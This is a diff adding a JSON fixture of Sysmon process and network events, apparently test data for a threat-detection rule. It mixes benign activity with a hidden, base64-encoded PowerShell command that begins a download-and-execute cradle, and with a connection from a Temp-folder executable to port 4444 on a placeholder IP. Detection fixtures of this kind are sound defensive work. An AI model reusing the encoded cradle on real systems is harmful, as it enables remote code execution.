@@ -1,0 +1,6 @@
+[
+  {"_time": "2026-12-27T09:03:11Z", "index": "sysmon", "EventCode": 1, "Computer": "WIN-WS01.corp.local", "User": "CORP\\bob", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA", "Hashes": "SHA256=DEMO_HASH_001"},
+  {"_time": "2026-12-27T09:04:00Z", "index": "sysmon", "EventCode": 1, "Computer": "WIN-WS02.corp.local", "User": "CORP\\alice", "ParentImage": "C:\\Windows\\explorer.exe", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe Get-Date", "Hashes": "SHA256=DEMO_HASH_BENIGN"},
+  {"_time": "2026-12-27T09:06:12Z", "index": "sysmon", "EventCode": 3, "Computer": "WIN-WS01.corp.local", "Initiated": "true", "Image": "C:\\Users\\bob\\AppData\\Local\\Temp\\upd.exe", "DestinationIp": "198.51.100.77", "DestinationPort": 4444},
+  {"_time": "2026-12-27T09:06:40Z", "index": "sysmon", "EventCode": 3, "Computer": "WIN-WS01.corp.local", "Initiated": "true", "Image": "C:\\Program Files\\Google\\Chrome\\chrome.exe", "DestinationIp": "142.250.193.14", "DestinationPort": 443}
+]
